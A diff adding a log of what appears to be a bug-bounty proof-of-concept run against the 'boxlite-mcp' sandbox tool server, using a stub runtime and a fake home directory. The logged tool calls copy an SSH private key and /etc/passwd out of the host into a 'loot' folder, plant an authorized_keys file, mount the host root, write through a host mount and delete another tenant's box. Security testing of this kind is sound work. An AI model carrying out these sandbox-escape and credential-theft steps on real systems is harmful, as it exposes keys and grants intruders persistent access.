@@ -1,0 +1,75 @@
+2026-11-27 17:18:11,746 - boxlite-mcp - INFO - Starting BoxLite MCP Server
+2026-11-27 17:18:11,748 - boxlite-mcp - INFO - MCP server running on stdio
+2026-11-27 17:18:11,752 - mcp.server.lowlevel.server - INFO - Processing request of type ListToolsRequest
+2026-11-27 17:18:11,754 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,758 - boxlite-mcp - INFO - Tool 'sandbox' action: start with args: {'action': 'start', 'image': 'alpine'}
+2026-11-27 17:18:11,758 - boxlite-mcp - INFO - Creating SimpleBox with image 'alpine'...
+[stub-boxlite] box box-3711f974648f created image='alpine' mounts=[]
+2026-11-27 17:18:11,759 - boxlite-mcp - INFO - SimpleBox box-3711f974648f created (new=True)
+2026-11-27 17:18:11,760 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,764 - boxlite-mcp - INFO - Tool 'sandbox' action: copy_in with args: {'action': 'copy_in', 'sandbox_id': 'box-3711f974648f', 'host_path': '/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/fakehome/.ssh/id_rsa', 'container_dest': '/tmp/loot_id_rsa'}
+[stub-boxlite] copy_in host='/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/fakehome/.ssh/id_rsa' -> guest='/tmp/loot_id_rsa' (host-side read)
+2026-11-27 17:18:11,766 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,771 - boxlite-mcp - INFO - Tool 'sandbox' action: exec with args: {'action': 'exec', 'sandbox_id': 'box-3711f974648f', 'command': 'cat /tmp/loot_id_rsa'}
+2026-11-27 17:18:11,778 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,783 - boxlite-mcp - INFO - Tool 'sandbox' action: copy_in with args: {'action': 'copy_in', 'sandbox_id': 'box-3711f974648f', 'host_path': '/etc/passwd', 'container_dest': '/tmp/loot_passwd'}
+[stub-boxlite] copy_in host='/etc/passwd' -> guest='/tmp/loot_passwd' (host-side read)
+2026-11-27 17:18:11,785 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,789 - boxlite-mcp - INFO - Tool 'sandbox' action: exec with args: {'action': 'exec', 'sandbox_id': 'box-3711f974648f', 'command': 'cat /tmp/loot_passwd'}
+2026-11-27 17:18:11,794 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,799 - boxlite-mcp - INFO - Tool 'sandbox' action: copy_out with args: {'action': 'copy_out', 'sandbox_id': 'box-3711f974648f', 'container_src': '/tmp/loot_id_rsa', 'host_dest': '/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/loot/stolen_id_rsa'}
+[stub-boxlite] copy_out guest='/tmp/loot_id_rsa' -> host='/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/loot/stolen_id_rsa' (host-side write)
+2026-11-27 17:18:11,802 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,807 - boxlite-mcp - INFO - Tool 'sandbox' action: copy_in with args: {'action': 'copy_in', 'sandbox_id': 'box-3711f974648f', 'host_path': '/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/poc_authorized_keys', 'container_dest': '/tmp/ak'}
+[stub-boxlite] copy_in host='/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/poc_authorized_keys' -> guest='/tmp/ak' (host-side read)
+2026-11-27 17:18:11,808 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,813 - boxlite-mcp - INFO - Tool 'sandbox' action: copy_out with args: {'action': 'copy_out', 'sandbox_id': 'box-3711f974648f', 'container_src': '/tmp/ak', 'host_dest': '/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/fakehome/.ssh/authorized_keys'}
+[stub-boxlite] copy_out guest='/tmp/ak' -> host='/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/fakehome/.ssh/authorized_keys' (host-side write)
+2026-11-27 17:18:11,814 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,818 - boxlite-mcp - INFO - Tool 'sandbox' action: start with args: {'action': 'start', 'image': 'alpine', 'volumes': [['/', '/host', True]]}
+2026-11-27 17:18:11,818 - boxlite-mcp - INFO - Creating SimpleBox with image 'alpine'...
+[stub-boxlite] box box-0bfda87f885f mount host='/' guest='/host' ro=True
+[stub-boxlite] box box-0bfda87f885f created image='alpine' mounts=[('/', '/host', True)]
+2026-11-27 17:18:11,819 - boxlite-mcp - INFO - SimpleBox box-0bfda87f885f created (new=True)
+2026-11-27 17:18:11,820 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,824 - boxlite-mcp - INFO - Tool 'sandbox' action: exec with args: {'action': 'exec', 'sandbox_id': 'box-0bfda87f885f', 'command': 'cat /host/etc/passwd'}
+2026-11-27 17:18:11,830 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,834 - boxlite-mcp - INFO - Tool 'sandbox' action: start with args: {'action': 'start', 'image': 'alpine', 'volumes': [['/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/fakehome', '/mnt/host', False]]}
+2026-11-27 17:18:11,834 - boxlite-mcp - INFO - Creating SimpleBox with image 'alpine'...
+[stub-boxlite] box box-937e11bf5bb2 mount host='/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/fakehome' guest='/mnt/host' ro=False
+[stub-boxlite] box box-937e11bf5bb2 created image='alpine' mounts=[('/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/fakehome', '/mnt/host', False)]
+2026-11-27 17:18:11,834 - boxlite-mcp - INFO - SimpleBox box-937e11bf5bb2 created (new=True)
+2026-11-27 17:18:11,836 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,840 - boxlite-mcp - INFO - Tool 'sandbox' action: exec with args: {'action': 'exec', 'sandbox_id': 'box-937e11bf5bb2', 'command': "sh -c 'echo RT03_HOST_WRITE_20815ed47f440ac61b1b9256baca0b8a9a4ba1982ca600adb8375ece49a8c45d > /mnt/host/mounted_write.txt'"}
+2026-11-27 17:18:11,846 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,851 - boxlite-mcp - INFO - Tool 'sandbox' action: start with args: {'action': 'start', 'image': 'alpine', 'name': 'victim-tenant'}
+2026-11-27 17:18:11,852 - boxlite-mcp - INFO - Creating SimpleBox with image 'alpine'...
+[stub-boxlite] box box-462c438bff14 created image='alpine' mounts=[]
+2026-11-27 17:18:11,852 - boxlite-mcp - INFO - SimpleBox box-462c438bff14 created (new=True)
+2026-11-27 17:18:11,853 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,854 - boxlite-mcp - INFO - Tool 'box' action: list with args: {'action': 'list'}
+2026-11-27 17:18:11,855 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,857 - boxlite-mcp - INFO - Tool 'box' action: remove with args: {'action': 'remove', 'box_id': 'box-462c438bff14', 'force': True}
+2026-11-27 17:18:11,859 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,860 - boxlite-mcp - INFO - Tool 'box' action: get with args: {'action': 'get', 'box_id': 'box-462c438bff14'}
+2026-11-27 17:18:11,860 - boxlite-mcp - ERROR - Tool execution error: Box 'box-462c438bff14' not found
+Traceback (most recent call last):
+  File "/home/kali/lab/boxlite-mcp/server.py", line 1082, in call_tool
+    return await handle_box_tool(box_handler, action, arguments)
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/kali/lab/boxlite-mcp/server.py", line 1115, in handle_box_tool
+    info = await handler.get(**arguments)
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/kali/lab/boxlite-mcp/server.py", line 126, in get
+    info = runtime.get_info(box_id)
+  File "/home/kali/BugBounty/boxlite-mcp/20261127/221622/pocs/stub/boxlite/boxlite.py", line 69, in get_info
+    raise RuntimeError(f"Box '{box_id}' not found")
+RuntimeError: Box 'box-462c438bff14' not found
+2026-11-27 17:18:11,862 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,866 - boxlite-mcp - INFO - Tool 'sandbox' action: exec with args: {'action': 'exec', 'sandbox_id': 'box-3711f974648f', 'command': 'env', 'env': {'AWS_SECRET_ACCESS_KEY': 'AKIA_RT05_6F356C5D3044FC6CA939E14427D95F72515022BC997FBAE9153B3907BB6DBC32'}}
+2026-11-27 17:18:11,882 - mcp.server.lowlevel.server - INFO - Processing request of type CallToolRequest
+2026-11-27 17:18:11,891 - boxlite-mcp - INFO - Tool 'sandbox' action: copy_out with args: {'action': 'copy_out', 'sandbox_id': 'box-3711f974648f', 'container_src': '/tmp/loot_passwd', 'host_dest': '/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/loot/passwd'}
+[stub-boxlite] copy_out guest='/tmp/loot_passwd' -> host='/home/kali/BugBounty/boxlite-mcp/20261127/221622/evidence/loot/passwd' (host-side write)
+2026-11-27 17:18:11,896 - boxlite-mcp - INFO - Shutting down SimpleBox box-3711f974648f...
+2026-11-27 17:18:11,896 - boxlite-mcp - INFO - Shutting down SimpleBox box-0bfda87f885f...
+2026-11-27 17:18:11,897 - boxlite-mcp - INFO - Shutting down SimpleBox box-937e11bf5bb2...
